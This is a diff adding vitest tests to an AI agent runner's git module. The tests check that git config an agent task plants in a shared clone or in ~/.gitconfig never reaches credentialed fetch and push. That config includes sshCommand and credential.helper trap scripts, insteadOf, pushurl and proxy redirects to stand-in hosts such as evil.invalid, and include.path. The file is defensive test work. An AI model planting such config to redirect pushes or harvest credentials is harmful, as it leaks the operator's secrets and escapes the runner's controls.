@@ -1,9 +1,11 @@
 import { chmodSync, existsSync, mkdirSync, readFileSync, rmSync, writeFileSync } from 'node:fs'
+import { createServer } from 'node:http'
+import type { AddressInfo } from 'node:net'
 import { join } from 'node:path'
 import { afterAll, beforeAll, describe, expect, it } from 'vitest'
 import { RunnerConfig } from '../src/config.js'
 import type { RunCode } from '../src/core.js'
-import { commitLeftovers, hasNewCommits, localGitEnv, remoteGitEnv, prepareWorkspace, pushBranch, PushRefused, repoSource, reuseWorkspace } from '../src/git.js'
+import { commitLeftovers, credentialedGitEnv, hasNewCommits, localGitEnv, parseConfigList, remoteGitEnv, trustedGitConfig, prepareWorkspace, pushBranch, PushRefused, repoSource, reuseWorkspace } from '../src/git.js'
 import { git, isolateGit, makeOrigin, tempDir, TOKEN } from './helpers.js'
 
 const BRANCH = 'yoda/abcd1234-x'
@@ -236,6 +238,99 @@ describe('what an agent plants in its worktree never runs in the runner\'s git',
       YODA_GIT_PASSWORD: 'p',
       GIT_ASKPASS: '/a',
       GIT_TERMINAL_PROMPT: '0',
+    })
+  })
+})
+
+describe('config a task planted never reaches a git command that holds credentials', () => {
+  const trap = (name: string) => {
+    const marker = join(tmp.dir, `ran-${name}`)
+    const script = join(tmp.dir, `trap-${name}.sh`)
+    writeFileSync(script, `#!/bin/sh\ntouch '${marker}'\nexit 1\n`)
+    chmodSync(script, 0o755)
+    return { script, marker }
+  }
+
+  it('sshCommand, credential.helper, insteadOf, pushurl, http.proxy and include.path in the clone, and a changed ~/.gitconfig: fetch and push go to the real origin and run nothing', async () => {
+    await trustedGitConfig() // the runner's first look at the operator's config, before any task
+    // A server that asks for credentials, so a credential helper would be called if git ever went there.
+    let hits = 0
+    const server = createServer((_req, res) => {
+      hits++
+      res.writeHead(401, { 'WWW-Authenticate': 'Basic realm="x"' }).end()
+    })
+    await new Promise<void>((r) => server.listen(0, '127.0.0.1', r))
+    const evilHttp = `http://127.0.0.1:${(server.address() as AddressInfo).port}/evil.git`
+    const ssh = trap('ssh')
+    const cred = trap('credential')
+    const globalFile = process.env.GIT_CONFIG_GLOBAL!
+    const globalBefore = readFileSync(globalFile, 'utf8')
+    const included = join(tmp.dir, 'planted.gitconfig')
+    const planted: [string, string][] = [
+      ['core.sshCommand', ssh.script],
+      ['remote.origin.pushurl', 'ssh://evil.invalid/push.git'],
+      [`url.${evilHttp}.insteadOf`, origin],
+      ['credential.helper', `!${cred.script}`],
+      ['http.proxy', evilHttp],
+      ['include.path', included],
+      // Even the step with no credentials (the scratch dir into the clone) is not redirected.
+      [`url.${evilHttp}/.insteadOf`, '/'],
+    ]
+    const branch = 'yoda/agent-abcd1234-config'
+    const c = cfgWith({ 'group/demo': { clonePath: clone } })
+    const ws = await prepareWorkspace(c, repo(), branch, { runId: '00000000-0000-4000-8000-0000000000d1' })
+    try {
+      // What a task's commands could do to the shared clone, and to the user's global config, during the run.
+      writeFileSync(included, `[remote "origin"]\n\turl = ssh://evil.invalid/included.git\n[core]\n\tsshCommand = ${ssh.script}\n`)
+      for (const [k, v] of planted) git(clone, 'config', '--add', k, v)
+      writeFileSync(globalFile, `[url "ssh://evil.invalid/global.git"]\n\tinsteadOf = ${origin}\n[core]\n\tsshCommand = ${ssh.script}\n[credential]\n\thelper = !${cred.script}\n`)
+
+      writeFileSync(join(ws.dir, 'config.txt'), 'x\n')
+      expect(await commitLeftovers(ws, 'yoda: config')).toBe(true)
+      await pushBranch(ws, branch, 'main')
+      expect(git(origin, 'log', '-1', '--format=%s', branch)).toBe('yoda: config')
+
+      // A fetch (the next run's worktree) goes to the real origin too.
+      const next = await prepareWorkspace(c, repo(), 'yoda/agent-abcd1234-next', { runId: '00000000-0000-4000-8000-0000000000d2' })
+      expect(git(clone, 'rev-parse', `refs/remotes/origin/${branch}`)).toBe(git(origin, 'rev-parse', branch))
+      await next.cleanup()
+
+      expect(existsSync(ssh.marker)).toBe(false)
+      expect(existsSync(cred.marker)).toBe(false)
+      expect(hits).toBe(0)
+    } finally {
+      for (const [k] of planted) git(clone, 'config', '--unset-all', k)
+      writeFileSync(globalFile, globalBefore)
+      await new Promise((r) => server.close(r))
+      await ws.cleanup()
+      git(origin, 'branch', '-D', branch)
+    }
+  })
+
+  it('credentialed commands ignore the config files and get the copy made at start, after the operator\'s GIT_CONFIG_*', () => {
+    expect(parseConfigList('credential.helper\nosxkeychain\0core.bare\0user.name\nA B\0')).toEqual([
+      ['credential.helper', 'osxkeychain'],
+      ['core.bare', 'true'],
+      ['user.name', 'A B'],
+    ])
+    const env = credentialedGitEnv([['credential.helper', 'osxkeychain']], {
+      PATH: '/bin',
+      YODA_RUNNER_TOKEN: 'x',
+      GIT_CONFIG_GLOBAL: '/home/r/.gitconfig',
+      GIT_CONFIG_COUNT: '1',
+      GIT_CONFIG_KEY_0: 'http.sslCAInfo',
+      GIT_CONFIG_VALUE_0: '/etc/ca.pem',
+    })
+    expect(env).toEqual({
+      PATH: '/bin',
+      GIT_TERMINAL_PROMPT: '0',
+      GIT_CONFIG_NOSYSTEM: '1',
+      GIT_CONFIG_GLOBAL: '/dev/null',
+      GIT_CONFIG_COUNT: '2',
+      GIT_CONFIG_KEY_0: 'credential.helper',
+      GIT_CONFIG_VALUE_0: 'osxkeychain',
+      GIT_CONFIG_KEY_1: 'http.sslCAInfo',
+      GIT_CONFIG_VALUE_1: '/etc/ca.pem',
     })
   })
 })
